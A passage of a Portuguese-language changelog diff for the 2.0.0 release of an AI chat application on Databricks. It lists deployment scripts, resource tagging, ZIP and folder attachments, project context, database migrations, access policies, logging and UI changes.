@@ -17,6 +17,2738 @@ into this file, as one dated version section, at release time by
 
 <!-- Adicione aqui as mudanças ainda não lançadas, em Added / Changed / Fixed / Removed. -->
 
+## [2.0.0] - 2026-12-11
+
+### Added
+
+- **Tags de recurso**: `--tag chave=valor` (repetível, até 24), `TAGS` e `-Tag` marcam o SQL Warehouse, o Lakebase, o job de auto-config e, pelo job, o catálogo, o schema, o volume e a função UC da instalação. O app grava as mesmas tags no `usage_context` de toda chamada ao AI Gateway (chat, embeddings, imagens, transcrição) e nas `query_tags` do SQL Warehouse, a partir de `AI_PRISM_RESOURCE_TAGS` (`app.yaml`). A tag `ai_prism_app` (nome do app) entra sempre e não pode ser sobrescrita; `application` continua reservada e com o valor `ai-prism`. Guia em `docs/tags.md`, com consultas de custo nas system tables.
+- **Serverless usage policy**: `--usage-policy-id` (`-UsagePolicyId`, campo 7 do notebook) atribui o consumo serverless do App e do job a uma policy que um admin já criou na conta. O bundle nunca cria a policy.
+- **Scripts de deploy**: `deploy.sh` (Linux/macOS) e `deploy.ps1` (Windows) fazem o deploy completo com um comando (`bundle deploy`, start, `apps deploy` e auto-config), parametrizados pelo perfil da CLI (sem host fixo), com `--lakebase-suspend-minutes`, `--classic-cluster-id` (workspace sem serverless) e as opções de tag.
+- **Guarda contra o Lakebase soft-deleted**: antes do deploy, `deploy.sh`/`deploy.ps1`/o notebook detectam um projeto `ai-prism` apagado de forma reversível por um `bundle destroy` anterior e mostram os comandos para restaurar ou purgar. Nada é purgado sozinho.
+- **Notebook instalador** `Instalar AI Prism.py`, gerado por `scripts/build-installer-notebook.py`: modos `verificar` (não cria nada) e `instalar`, com os campos de catálogo, serverless, minutos do Lakebase, usage policy e tags.
+- **psycopg2-binary fixado** no ambiente do job de auto-config (`2.9.10`), com instalação em runtime como fallback no cluster clássico.
+- O auto-config marca os objetos UC que cria e reconcilia as tags a cada deploy: o valor atual é reimposto e as chaves que saíram da configuração são removidas. Um catálogo pré-existente e compartilhado não é tocado.
+- Testes unitários de `server/resourceTags.js` em `tests/resourceTags.test.mjs` (`node --test tests/resourceTags.test.mjs`).
+- **Credencial de MCP no catálogo**: ao publicar um serviço novo no catálogo MCP do admin, o app lê
+  a configuração dele (metadados do UC) e **recusa** serviços que usam uma única credencial
+  compartilhada para todos (`shared_credential`); a classe verificada fica em
+  `app_mcp_catalog.credential_class` (coluna nova, idempotente) e entradas já publicadas continuam visíveis.
+- **Compactação de conversa**: `/compactar [instruções]` e compactação automática (mais de 40 mensagens
+  ou 60% da janela) resumem o histórico antigo e mantêm as últimas mensagens; um divisor marca o ponto.
+  Tabela nova `chat_compactions` (DDL idempotente; a sonda do schema agora a checa).
+- **Scale-to-zero do Lakebase**: pool ocioso fecha em 2 min (`PG_POOL_IDLE_TIMEOUT_MS`), `/api/keepalive`
+  com ping da aba visível, e `lakebase_suspend_timeout` no bundle (padrão `600s`, antes fixo em 30 min).
+- **Fundação AppKit (opt-in)**: `APPKIT_BOOT=1` sobe o app por `createApp({ plugins: [server()] })` do
+  `@databricks/appkit` (build `npm run build:server:appkit`, ESM/Node 22), montando o Express atual sem
+  reescrever rotas; o caminho padrão (`server-dist/index.cjs`) não muda. `npm run typecheck` (`tsc --noEmit`,
+  `allowJs`) e ADR em `docs/adr/0001-appkit.md` com decisões, limites e plano de migração.
+- **Operação e CI**: CI roda todos os testes, confere `client/dist`/`server-dist` em sincronia e valida o
+  bundle quando há credenciais; `npm run smoke` (pós-deploy: auth, chat, artefato, persistência) e
+  `npm run loadtest` (1/5/20/50 usuários); dashboard operacional (rascunho) em `dashboards/ai-ops.lvdash.json`;
+  docs de threat model, FAQ de segurança, operação, governança de frota e performance.
+- **Limites de turno**: `TURN_TOOL_BUDGET_MS` (tempo máximo de ferramentas, desligado por padrão),
+  `TOOL_RECAP=on` e `TOOL_SOURCE_ROUTING=on`; embeddings em fila FIFO (concorrência 2).
+- `server/a2aGuard.js`, `server/runIdentity.js` e `server/toolMetadata.js` portados
+  do fork como módulos genéricos, com testes. O guard de saída (https, sem redirect,
+  allowlist, SSRF) fica pronto para o A2A.
+- **Testes de isolamento entre dois usuários** (`server/isolation.test.js`): sessões,
+  mensagens, variantes, tool calls, embeddings e busca semântica, artefatos, conexões
+  MCP, skills, conversa Genie e custos. Roda contra o Postgres local
+  (`npm run local:up`) e é pulado quando ele não está disponível.
+- **Design tokens da UI** em `client/src/styles/tokens.css`, com valor claro e escuro por token
+  de cor (incluindo `--accent-strong`, `--accent-text`, `--danger`/`--success`/`--warning`/`--info`,
+  cores de desabilitado e `--focus-ring`). Também: escala tipográfica de 6 passos, ritmo de
+  espaçamento 8/24/32 px, 4 raios, 3 sombras, uma escala de z-index e 3 durações de movimento.
+  O tema do Tailwind lê todos eles (`text-faint`, `bg-accent-strong`, `rounded-card`, `z-modal`,
+  `duration-fast`). Guia em `docs/ui-tokens.md`.
+- Um único anel de foco de teclado global (`:focus-visible`, 2px `--focus-ring`, offset 2px),
+  visível também nos controles escritos com `outline-none` (composer, inputs, editores).
+- `prefers-reduced-motion: reduce` agora desliga animações e transições (`none`), inclusive o
+  cursor piscante do streaming, que fica parado e visível.
+- Teste de navegador `client/src/styles/tokens.browser.test.js`: o CSS é compilado a partir do código-fonte
+  (config do Vite, em memória; usa `vite`, `tailwindcss`, `postcss` e `autoprefixer`, que já são devDependencies)
+  e carregado no Chrome headless via DevTools protocol, sem Playwright nem Puppeteer. O teste confere o anel de foco,
+  o reduced motion e as pontes de token pelos estilos computados. Sem Chrome, os testes
+  são pulados com o motivo impresso.
+- **As fontes do Genie One citam o que ele realmente usou.** O agente Genie para o qual a pergunta foi encaminhada,
+  as tabelas de todas as consultas (não só a última), views e metric views tipadas, o número de trechos de
+  conhecimento consultados e as conversas anteriores do Genie One que ele reaproveitou, além da própria conversa.
+  Um link para o Databricks só existe para o ativo que o próprio usuário consegue ver (conferido com o token dele,
+  só no host do workspace); `GENIE_ONE_LINK_SOURCES=off` desliga a leitura de links do texto.
+- **Uma chamada direta a um Genie Agent também cita o próprio agente**, com link quando o usuário o enxerga.
+- **Fontes com os novos tipos de ativo (A30-3).** Os cartões e o popover de fontes mostram ícone e rótulo próprios, em
+  pt, en e es, para view, metric view, Genie Agent, conversa anterior do Genie One e conhecimento do Genie (este com a
+  contagem de trechos). "Abrir no Databricks" aparece só quando a fonte tem link seguro. Um tipo que a interface não
+  conhece aparece com rótulo e ícone neutros, em vez de "Ferramenta externa".
+- **Extrator de arquivos ZIP em worker isolado (base do anexo de ZIP e pasta, item 31).** Novo módulo
+  `server/archive/` (limites, política de membros, guard, pool e bundle) e o worker `server-dist/archive-worker.mjs`:
+  cada ZIP é aberto em um `worker_thread` novo, com limite de memória do V8, timeout de 30 s e fila de 4 (além de
+  2 execuções simultâneas). Ainda sem rota nem UI: elas chegam nas próximas PRs.
+- **Anexo ZIP no chat (B31-2).** Um `.zip` (ou uma pasta empacotada pelo cliente) conta como um dos 10 anexos, com até
+  50 MiB. O servidor extrai o conteúdo num worker isolado, coloca até 200 mil caracteres de texto no contexto e nomeia,
+  com o motivo, os membros que não foram lidos (imagens, binários, ocultos, segredos, arquivos aninhados). O manifesto
+  do pacote fica em `chat_messages.attachments` como objeto (anexos comuns continuam sendo o nome, sem migração), e a
+  lista de fontes ganha até 8 fontes de membro mais uma do pacote. Chat, continuar e regenerar leem o mesmo manifesto.
+  Recusas (`zip_encrypted`, `zip_bomb`, `zip_unsafe_path` e as demais) chegam ao cliente como erro SSE com o código; cota
+  por usuário (10 arquivos a cada 10 min, 1 GiB descompactado por hora, 1 extração por vez) responde 429, fila cheia
+  responde 503, uma recusa carrega os bytes que o guard realmente descompactou antes de recusar (0 se recusou só pelos cabeçalhos, inclusive através do worker) e é cobrada do teto por hora pelo maior entre esse valor e o tamanho enviado, e as recusas por usuário têm limite próprio (10 por hora), e `ARCHIVE_UPLOADS=off` desliga o recurso (400). `/api/models` publica `archive_extensions` e
+  `archive_policy` para o pré-filtro da interface.
+- **ZIP como arquivo de referência de projeto (B31-3, item 31).** `POST /api/projects/:id/files` aceita `.zip`: o
+  arquivo é aberto pelo guard e pelo worker do B31-1 e cada membro legível vira uma linha de `project_files` com o
+  nome `arquivo/caminho/relativo`. Membros além das vagas livres do projeto são pulados (`over_count`) e a resposta é
+  200 `{ files, skipped: [{ path, reason }] }`; 409 `too_many_files` só quando o projeto já está cheio. Um ZIP
+  recusado (caminho inseguro, cifrado, bomba, entradas demais, vazio) responde 400 com o código `zip_*` e não grava
+  nada. `ARCHIVE_UPLOADS=off` devolve 400 `unsupported_file` para `.zip`.
+- **Anexar pasta e ZIP na interface (B31-4, item 31).** O menu "+" do compositor ganha "Anexar pasta" (e o seletor de
+  arquivos passa a aceitar `.zip`); soltar uma pasta no compositor também funciona (`webkitGetAsEntry`, com
+  `readEntries` repetido até vir vazio). O navegador aplica a política que o servidor publica em `/api/models`
+  (`archive_policy`: tipos, ocultos, pastas ignoradas, segredos, limites) e mostra uma linha de confirmação antes de
+  enviar ("34 arquivos serão enviados, 120 ignorados · 1,2 MB", com a lista e o motivo de cada um); imagens dentro de
+  uma pasta ou ZIP aparecem como "não lidas" (D16). Só então a pasta vira **um** `.zip` com os caminhos relativos
+  (nenhum caminho do disco do usuário sai do navegador) e vai pelo mesmo caminho do servidor de um ZIP escolhido
+  (`payload.bundleOrigin`). A mensagem enviada mostra um chip "lidos / ignorados" com a lista dos ignorados e o motivo;
+  as recusas do servidor (`zip_*`) aparecem com texto próprio em pt/en/es. O painel de arquivos do projeto ganha
+  "Anexar pasta" e aceita `.zip`, e lista o que o servidor não pegou. Tudo fica oculto com `ARCHIVE_UPLOADS=off`.
+- **Miniatura de pré-visualização para decks, planilhas e documentos (C7, servidor).** `GET /api/artifacts/:kind/:id/thumbnail`
+  devolve um SVG 640×360 composto no servidor: o primeiro slide do deck (com os tokens do design system, sem as fontes web,
+  gráficos e ativos resolvidos), a primeira tabela da planilha (8 linhas × 6 colunas, cabeçalho na cor de destaque do tema)
+  ou o topo do documento (título e cerca de 8 linhas, sem markdown). Cada versão selada tem a sua (`?v=`) e uma versão
+  compartilhada devolve a dela em `GET /api/shares/:token/thumbnail` (`private, no-cache` + ETag: um link revogado deixa de
+  servir). A listagem de artefatos e os metadados de versão ganham `thumbnailUrl`. Não há interface nesta entrega.
+- **Os gráficos do deck vão como imagem PNG no .pptx (CH6).** Cada gráfico do slide (`figure[data-prism-chart]`) é
+  rasterizado no navegador, com o mesmo renderizador, as mesmas fontes do design system e o mesmo tema do chat e da
+  prévia, e exportado como uma única imagem: em 2x, em 1,5x ou 1x quando o PNG passa de 600 KB, sobre o fundo opaco
+  do slide. O código de rasterização carrega junto com o runtime de gráficos, fora do bundle inicial. Se o PNG não
+  puder ser gerado, o gráfico segue como a imagem SVG de antes. Slides antigos com SVG desenhado à mão não mudam.
+- **Avaliação dos gráficos escolhidos pelo modelo (CH9).** `scripts/chart-eval.mjs` roda 24 casos (tipos de dado, pedidos
+  explícitos com negação, "melhor/mejor/prefiero" e 4 edições com `update_chart`) contra o AI Gateway, com o texto de
+  sistema, o validador e a ferramenta reais, e pontua tipo aceitável, pedido atendido, contenção, destaque e dados
+  intactos nas edições. Não roda no CI (custo do gateway).
+- **Instruções e arquivos do projeto chegam ao turno** (`server/projectContext.js`, ADR 0013). Até aqui as
+  instruções (até 20.000 caracteres) e os arquivos de um projeto eram guardados, mas nenhum turno os lia.
+  Agora todo turno de uma conversa de projeto, em `/api/chat`, `/continue` e `/regenerate`, leva as instruções
+  por inteiro e os arquivos na ordem de envio, até `PROJECT_CONTEXT_FILES_MAX_TOKENS` tokens (padrão 32.000;
+  `0` desliga os arquivos). O primeiro arquivo que não cabe entra em parte se sobrar ao menos 1.000 tokens; os
+  que não foram lidos são nomeados ao modelo. Entra pelo registro de provedores de contexto (sem tocar em
+  `server/turn.js` nem `server/llm.js`), com a leitura feita como quem pergunta (RLS): membros, direto ou por
+  grupo, recebem o mesmo contexto; quem não é membro e o admin do app não recebem nada. A saída é idêntica
+  byte a byte para um projeto inalterado (cache de prompt) e a leitura tem limite de 1,5 s: lenta ou
+  falhando, o turno segue sem o projeto.
+- **`GET /api/projects`** devolve `{ projects, limits }` com os limites reais (nome, descrição, instruções,
+  tamanho e número de arquivos, caracteres extraídos, orçamento do contexto, extensões aceitas).
+- **`GET /api/projects/:id/files`** informa, por arquivo, `context` (`full` | `partial` | `excluded`),
+  `context_tokens`, `extracted_chars` e `truncated_at_upload`, e os totais em `context`, pela mesma seleção
+  que o turno usa.
+- **Autoria por mensagem** (migração `0009_project_context`, ADR 0014): `chat_messages.sent_by`, carimbado
+  por um trigger a partir da identidade da transação (o cliente não consegue falsificar); as mensagens da
+  API trazem `sent_by` (nulo nas antigas). A coluna `project_files.context_tokens` guarda a contagem feita no
+  envio (arquivos antigos são contados no banco, na leitura, sem trazer o texto para o app e sem gravar nada: `project_files` não tem política de UPDATE de propósito).
+- **Leitura do contexto limitada também no banco**: a transação roda com `SET LOCAL statement_timeout` logo abaixo do limite de 1,5 s do provedor, então o Postgres cancela a consulta lenta e a conexão volta ao pool (antes só se parava de esperar e a conexão ficava ocupada até 60 s). Só o texto dos arquivos que a seleção lê é buscado; com orçamento 0 nenhum texto é transferido.
+- **Membros do projeto leem os artefatos de um chat compartilhado, somente leitura (migração
+  `0012_project_artifact_read`).** Até agora as apresentações, planilhas, documentos e imagens gerados por
+  um membro apareciam como cartões quebrados para os outros. A nova política `aipj_member_read` (só
+  `FOR SELECT`, participação como conjunto, sem chamada por linha) em `chat_decks`, `chat_spreadsheets`,
+  `chat_documents` e `chat_images` deixa cada membro atual abrir e exportar o artefato; os getters devolvem
+  `read_only: true` (imagem: cabeçalho `X-Artifact-Read-Only`) e qualquer salvamento ou edição com IA de
+  quem não criou responde 403 `artifact_read_only`, antes de chamar o modelo. Quem sai do projeto, e um
+  admin sem participação, continuam recebendo 404. Escritas seguem só do criador, no banco e no app.
+- **Tile de custo da busca na web na página Custos** (só para admins): chamadas e custo do período
+  escolhido, chamadas por dia, divisão por provedor e usuários mais ativos (como hash com chave, nunca
+  e-mail), lidos do razão de uso do próprio app, então funciona sem SQL warehouse. Chamadas sem preço
+  aparecem separadas, com uma estimativa ao preço em vigor. Abaixo do tile, o editor **Preço por 1.000
+  chamadas** (todos os provedores ou um provedor visto no período, de 0 a 1000 USD; vazio remove) vale
+  só para as próximas chamadas e entra na auditoria como `tool_price.set`.
+  `GET /api/admin/usage/tools` e `PUT /api/admin/tool-prices/:key`; ADR 0015; docs em en, pt-BR e es.
+- **Busca de sessões na barra lateral com candidatos HNSW, atrás de `SEARCH_VECTOR_ANN=on` (desligado por padrão).**
+  Com 70.000 vetores de mensagens sob a RLS, a consulta exata levou p50 483 ms; o novo caminho parte do índice
+  `idx_msg_emb_hnsw`, lê as `K = max(400, limit*20)` mensagens mais próximas, agrupa por sessão e, se poucas
+  sessões enormes ocuparem todo o `K`, lê novas rodadas que pulam as já achadas. Medido com 100.000 embeddings
+  reais e 75 perguntas fora do corpus, como papel sem `BYPASSRLS`: p50 51 ms e sobreposição do top-20 de
+  sessões média 0,997 (p5 0,95). O escopo (sessões próprias, projetos, sem chats temporários) é o mesmo da
+  consulta exata; sem a flag nada muda, e com pgvector anterior a 0.8 o app mantém a consulta exata e avisa
+  uma vez. Não há migração nem mudança de índice. O bench reprodutível é `scripts/bench/q5-ann.mjs`; a
+  operação está em `docs/operations.md` §6.13.
+  Qualquer rodada curta ou vazia do HNSW (mesmo com `limit` sessões ou cruzando o piso) nunca prova nada: se as rodadas não provam estar completas
+  (ou o teto de 8 rodadas chega com menos de `limit` sessões), a chamada é respondida pela consulta exata.
+- **`GET /api/admin/audit` filtra por `action` e por `actor`.** `action` é um prefixo literal (`share.`), `actor` um hash
+  exato; `actorLabel` (o e-mail) aparece só para quem é admin hoje.
+- **API da Central de observabilidade (O2).** Duas rotas só para administradores: `GET /api/admin/observability/activity` (atividade por
+  dia, usuário e tipo, até 90 dias: chats, respostas, artefatos criados e editados, imagens, chamadas de ferramenta com erros, modelos,
+  tokens e custo, com cache de 60 s) e `GET /api/admin/observability/meta`. Só metadados: o administrador vê e-mails, contagens e datas,
+  nunca título nem conteúdo de chat ou artefato. Abrir a atividade de uma pessoa fica registrado na auditoria
+  (`observability.user_view`) antes de qualquer dado ser lido.
+- **Revogar um compartilhamento exige um motivo.** `POST /api/admin/shares/:id/revoke` (1 a 500 caracteres) revoga, avisa o dono do
+  compartilhamento e grava a auditoria na mesma transação. `GET /api/admin/shares` agora lista todos os compartilhamentos (filtros de
+  situação e dono, destinatários com o tipo de acesso, versões e última visualização).
+- **Aba Compartilhamentos na Central de observabilidade (O4).** Em Observabilidade > Compartilhamentos, o administrador vê todos os
+  compartilhamentos da plataforma só como metadados (dono, destinatários, item, versões, acesso, expiração, criação, situação e última
+  visualização), filtra por situação e dono e pagina. Revogar pede um motivo (até 500 caracteres), avisa o dono e fica na auditoria.
+- **Migrações de schema versionadas** (`server/migrations/NNNN_<nome>.{up,down}.sql`,
+  `server/db/migrate.js`, `scripts/migrate.mjs status | up | down --to N --yes`): o boot aplica as
+  pendentes sob um advisory lock do Postgres, cada uma numa transação com a sua linha em
+  `schema_migrations` (versão, nome, SHA-256, data). Substitui a sonda de colunas + DDL
+  idempotente, que podia deixar coluna faltando quando alguém esquecia de atualizar a sonda,
+  não tinha rollback e deixava dois processos rodarem DDL ao mesmo tempo. `0001_baseline` é
+  o DDL da 1.4 sem mudança (`pg_dump --schema-only` normalizado idêntico); um banco 1.4 com o
+  catálogo completo do baseline (tabelas, colunas, índices e constraints) é registrado como
+  versão 1 sem rodar DDL, e um 1.x mais antigo ou parcial recebe o baseline idempotente.
+  `down --to 0` deixa o schema vazio. Arquivo aplicado e depois editado é recusado. O pool, a
+  identidade de conexão e `ensureSpGrants` foram, sem mudança, para `server/db/pool.js`, que
+  exporta `withClient` e o novo `withTx` (transação); `server/db.js`
+  reexporta os mesmos nomes. Runbook de upgrade/rollback em `docs/operations.md` §6.4.
+- **CI roda a suíte inteira**: `npm test` (`tests/run.mjs`) descobre todos os `*.test.js`/`*.test.mjs`
+  de `server`, `shared`, `scripts`, `tests` e `client/src` (26 testes antes órfãos agora rodam).
+  Na CI, nenhum teste pode ser pulado e a suíte de isolamento entre dois usuários precisa passar 10/10.
+- **Fake do AI Gateway** (`scripts/fake-gateway.mjs`, `npm run fake-gateway`): streaming com
+  `delta.content`, `reasoning_content` e `tool_calls` indexados, `usage`, `[DONE]`, respostas não
+  streaming e embeddings. Também gera um bloco `document` quando o prompt pede um documento. Os
+  formatos estão fixados numa gravação de um gateway real (`tests/fixtures/gateway-shapes.live.json`).
+- **Testes de rota** (`tests/routes.test.mjs`): o `app` real numa porta efêmera, com dois usuários
+  (leitura, listagem e exclusão de um chat alheio são negadas).
+- **Smoke na CI**: `npm run smoke` contra `node server/index.js` + fake gateway + Postgres da CI,
+  incluindo o passo de artefato (`SMOKE_SKIP_ARTIFACT=0`).
+- **E2E + acessibilidade** (`npm run test:e2e`, `client/e2e/`): fluxos do usuário e uma régua de
+  regressão (axe em 4 telas × 2 temas × 2 larguras, Lighthouse, alvos de toque < 24 px, elementos sem
+  nome, estilos avulsos) sobre o client compilado com `/api` respondido por fixtures gravadas.
+  O job falha se qualquer contagem subir; `E2E_STRICT=1` passa a falhar em violações `serious`/`critical`.
+- **Fragmentos de changelog** (`changelog.d/`, `scripts/changelog-fragments.mjs`): cada PR adiciona um
+  arquivo em vez de editar o `CHANGELOG.md`; `release <versão>` consolida os fragmentos.
+- `npm audit` na CI (só relatório, por enquanto).
+- **Documentação em inglês, português e espanhol**: o inglês passa a ser o idioma canônico.
+  `README.md`, `SECURITY.md`, `CONTRIBUTING.md`, `docs/onboarding-deployment.md`,
+  `docs/security-faq.md`, `docs/operations.md` e `docs/costs-and-positioning.md` estão em inglês;
+  o texto em português foi para `README.pt-BR.md` e `docs/pt-BR/`, e o espanhol para `docs/es/`
+  (todas essas páginas e o índice; tradução assistida, aguardando revisão nativa), com um
+  `README.es.md` provisório. Cada página traz um seletor de idioma abaixo do título.
+- **Índice de docs** (`docs/README.md`, com versões pt-BR e es) e **glossário trilíngue**
+  (`docs/glossary.md`) gerado a partir dos catálogos da interface, para docs e UI usarem as
+  mesmas palavras.
+- **Guarda de tradução** (`scripts/check-docs-i18n.mjs`): falha quando o inglês muda e a tradução
+  continua marcada como em dia, quando títulos, tabelas ou blocos de código divergem, quando um
+  comando é "traduzido", quando um link ou âncora quebra ou quando falta o seletor de idioma.
+  Funciona em clone raso (hash do blob, sem histórico). `--report` gera `docs/i18n-status.md`,
+  `--glossary` gera o glossário, `--stamp` registra uma sincronização. Também falha quando um
+  documento obrigatório não existe em algum idioma, quando uma página anuncia um Node.js mais
+  antigo que o `engines` do `package.json`, e quando um nome proibido aparece em qualquer arquivo
+  ou nome de arquivo do repositório, inclusive com espaços, hífens, sublinhados ou quebra de
+  linha no meio (lista com hash e salt no `docs/i18n.json`, gerada por `--hash-terms <arquivo>`
+  a partir de um arquivo privado fora do repo, mais `DOCS_PROHIBITED_TERMS`; o erro nunca
+  imprime o termo, e com `--ci` uma lista vazia falha). Ainda não roda na CI.
+- **Dashboard de operação no bundle**: `databricks.yml` declara `dashboards.ai_prism_ops`
+  (`dashboards/ai-ops.lvdash.json`, "AI Prism — Operations") ao lado do de custos, no mesmo
+  warehouse. Um `bundle deploy` entrega os dois; o de operação fica como rascunho até alguém
+  publicá-lo. As consultas dos dois foram executadas num workspace de teste.
+- **Smoke pós-deploy nos scripts de deploy**: `deploy.sh` e `deploy.ps1` rodam `npm run smoke`
+  contra a URL do app (com o token OAuth do perfil, nunca impresso) depois do auto-config e saem
+  com código != 0 se ele falhar. Pular: `--skip-smoke` / `-SkipSmoke` / `AI_PRISM_SKIP_SMOKE=1`.
+- `tests/deployWrappers.test.mjs` (os dois scripts, com CLI e npm falsos) e
+  `tests/bundleDashboards.test.mjs` (todo dashboard declarado; widgets só leem datasets que existem).
+- **Um turno por conversa** (`server/turnLock.js`): enquanto um turno roda numa sessão, um segundo
+  pedido de `/api/chat`, `/continue` ou `/regenerate` na mesma sessão recebe `409
+  {"error":"turn_in_flight"}` antes de abrir o stream. Antes, um duplo envio ou uma segunda aba
+  rodavam dois turnos sobre o mesmo histórico, intercalando as respostas e duplicando as linhas do
+  taxímetro. O bloqueio é por processo e libera ao fim do turno (inclusive com erro); um turno sem
+  nenhum evento há 15 minutos pode ser assumido por um novo.
+- **`GET /api/sessions/:id`**: devolve a sessão do usuário com `busy: { since }` enquanto um turno
+  roda nela (`busy: null` quando livre); 404 para a sessão de outro usuário.
+- **Registro de provedores de contexto** (`registerTurnContextProvider` em `server/turn.js`):
+  módulos do servidor podem acrescentar mensagens de sistema a cada turno, depois das skills, nas
+  três rotas. Um provedor que falha só perde as próprias mensagens, nunca o turno.
+- **`GET /api/health`** (`server/routes/health.js`): responde `200 {status, db:'ok', version, commit,
+  uptime_s}` quando um `SELECT 1` no Lakebase volta em até 2 s, e `503 {status:'degraded'}` quando falha
+  ou passa disso. Usa o pool compartilhado com a identidade de quem chama (atrás do `auth`); o próprio
+  Postgres aborta a consulta em 2 s (`SET LOCAL statement_timeout`), então a conexão volta livre ao pool
+  em vez de ficar presa à consulta abandonada, e só uma verificação roda por vez por processo. `version`
+  é gravada no bundle no build (e registrada no log ao subir); `commit` vem de `AI_PRISM_COMMIT`.
+- **Request id em toda resposta** (`server/middleware/requestId.js`): cabeçalho `x-request-id` em todas
+  as respostas, inclusive recusas precoces (CSRF, 404) e as do próprio AppKit (`GET /health`). Um `x-request-id` recebido é mantido quando é um
+  id seguro (até 128 caracteres de `[A-Za-z0-9._:-]`); senão o servidor gera um UUID.
+- **Logs estruturados com redação** (`server/log.js`): cada linha do servidor é um objeto JSON com
+  exatamente `ts, level, request_id, user_hash, route, status, duration_ms, msg`. Cada requisição `/api`
+  escreve uma linha de acesso; avisos de dentro do turno levam o `request_id` da requisição. E-mails,
+  tokens (bearer, PAT, JWT) e SQL são removidos da mensagem, e campos fora desses oito nunca são escritos
+  (sem prompt, resposta ou argumento de tool). Nenhum `console.*` sobra em `server/` (teste de contagem).
+- **Spans OpenTelemetry `llm.call` e `tool.call`** (`server/telemetry.js`, `server/llm.js`,
+  `server/tools.js`): `llm.call{gen_ai.request.model, gen_ai.usage.input_tokens,
+  gen_ai.usage.output_tokens, cost_usd, status}` em toda chamada ao gateway e `tool.call{tool.name,
+  tool.kind, duration_ms, status}` em toda tool. Só exportam quando `OTEL_EXPORTER_OTLP_ENDPOINT` está
+  definida (o AppKit registra o exporter); sem ela os spans não fazem nada e nada falha.
+- **`docs/operations.md` §1–§3** (EN, pt-BR, es): health, formato e consultas do log, nomes e atributos
+  dos spans e como consultar `otel_spans`.
+- **Schema dedicado `ai_prism` com menor privilégio para o service principal** (migração
+  `0002_schema_ai_prism`): as 20 tabelas do app e a `schema_migrations` saem do `public` para o
+  schema `ai_prism`, levando junto as sequências, os índices (inclusive o HNSW do pgvector) e as
+  linhas; o `down` devolve tudo ao `public`. O app conecta com `search_path = ai_prism, public`,
+  definido uma vez por conexão (a extensão `vector` continua no `public`). Depois do deploy, o SP
+  tem só `USAGE` no schema, DML nas tabelas do app, `USAGE/SELECT` nas sequências e `SELECT` em
+  `schema_migrations`. Não é dono de nenhuma tabela e não tem grant explícito no `public`. Isso
+  fecha a metade de privilégio da linha G2 do threat model.
+- **Hand-off de dono para bancos com donos misturados**: num deploy real o SP é dono da maioria das
+  tabelas e quem fez o deploy é dono de `app_admins`, e nenhum dos dois consegue passar as tabelas
+  para o outro. Um role neutro `NOLOGIN`, `ai_prism_owner`, recebe as
+  tabelas em três etapas: `prepare` (job de auto-config, antes de publicar o código), a `0002` (na
+  primeira requisição do SP) e `grants` (depois do smoke). Sem o hand-off, a `0002` é adiada sem
+  mudar nada: o app segue no `public` e tenta de novo um minuto depois.
+- **`scripts/migrate.mjs prepare | grants [--role R]`** e **`up --role R`** (aplica os grants
+  depois das migrações). `grants` é idempotente; `--role` usa `DATABRICKS_CLIENT_ID` por padrão.
+- **`PG_SSL_VERIFY`**: liga a verificação da cadeia TLS do Postgres (trust store do Node ou
+  `PG_SSL_CA`). `PG_SSL_REJECT_UNAUTHORIZED` continua como nome antigo e um `0` explícito em
+  qualquer um dos dois desliga a verificação. O padrão sem CA e sem a chave não mudou.
+- **Erros que não derrubam o app**: um `ErrorBoundary` envolve o app inteiro, a lista de mensagens e
+  cada mensagem. Uma mensagem salva malformada (ex.: `attachments` com objetos) vira o cartão
+  "Não foi possível exibir esta mensagem" em vez de uma tela branca; um erro geral mostra
+  "Algo deu errado" com **Recarregar** (`client/src/app/ErrorBoundary.jsx`). `BlockErrorBoundary`
+  isola um bloco (gráfico, tabela, …) com o cartão "Não foi possível exibir esta parte da mensagem";
+  o `Message.jsx` passa a usá-lo em cada bloco no PR do W1-8.
+- **Turno que falha fica na conversa**: quando `/api/chat`, `/continue` ou `/regenerate` falham, o
+  prompt do usuário continua visível, a linha do assistente é marcada com `error` e aparece um cartão
+  inline com **Tentar de novo** (reenvia com os mesmos anexos, gera a resposta que faltou ou
+  regenera), **Copiar prompt** e **Detalhes**. O cartão substitui a bolha vazia que ainda oferecia
+  Copiar/Ouvir/Regenerar (`client/src/app/hooks/useTurnStream.js`, `ChatView.jsx`).
+- **Conversa não encontrada**: `#/chat/<id>` de uma conversa inexistente, excluída ou alheia mostra
+  "Conversa não encontrada" com **Voltar ao histórico** e **Nova conversa**, em vez de cair calado no
+  Welcome (`client/src/app/NotFound.jsx`).
+- **Mensagens de erro amigáveis**: falhas do backend e da rede são mapeadas para textos traduzidos
+  (rede, serviço indisponível, limite de taxa, sessão expirada, permissão, tamanho, tempo, não
+  encontrado, servidor); o texto bruto fica atrás de **Detalhes** (`client/src/lib/errors.js`).
+- **Rotas por hash** em `client/src/app/routes.js`: `#/chat/:id`, `#/history`, e já reconhece
+  `#/costs` e `#/projects/:id` (ainda abrem uma conversa nova).
+- Guia do usuário: `docs/user-guide.md` (barra superior, links, erros), com `docs/pt-BR/` e `docs/es/`.
+- **Menu de comandos `/` no compositor**: `/compactar`, `/contexto`, `/nova`, `/modelo`,
+  `/skills`, `/custo`, `/historico`, `/configuracoes` e `/ajuda`, digitáveis em qualquer idioma da
+  interface (acentos opcionais, espaços no fim ignorados). O menu filtra enquanto você digita e só
+  lista o que a instalação executa; `/ajuda` mostra comandos e atalhos de teclado. Os comandos
+  usam as ações do shell (`client/src/app/ChatView.jsx`): nova conversa, histórico, configurações,
+  aba Skills, troca de modelo, medidor de custo e o tamanho da última requisição
+  (`client/src/lib/slashCommands.js`, `client/src/components/composer/SlashMenu.jsx`). O compositor
+  já aceita fixar skills (`skills`), ainda não ligado ao app.
+- **Menu `+` no compositor**: anexar documentos, imagens, áudio/vídeo (quando o workspace transcreve
+  mídia) e entrar nos comandos, em grupos curtos; substitui o clipe que só abria o seletor nativo
+  (`client/src/components/composer/PlusMenu.jsx`).
+- **Guia do usuário** (`docs/user-guide.md`, com `docs/pt-BR/` e `docs/es/`): seção do compositor.
+- **E2E do compositor** (`client/e2e/composer.spec.mjs`): fluxos só com teclado e com mouse,
+  filtro sem acentos, colar e arrastar, bolha otimista, tamanhos de alvo em 390 e 1440 px e axe
+  com cada menu aberto.
+- **Chips de ferramenta com estado**: cada chamada de ferramenta no chat mostra em execução (segundos
+  decorridos), concluída (duração) ou falhou (duração + primeira linha do erro, legível sem abrir o
+  chip); expandir mostra a pergunta e o resultado. A linha "Pensando…" não aparece mais junto de um
+  chip em execução (`client/src/components/message/`).
+- **Notas de recuperação**: avisos de resposta truncada, turno encerrado antes (laço, rodadas,
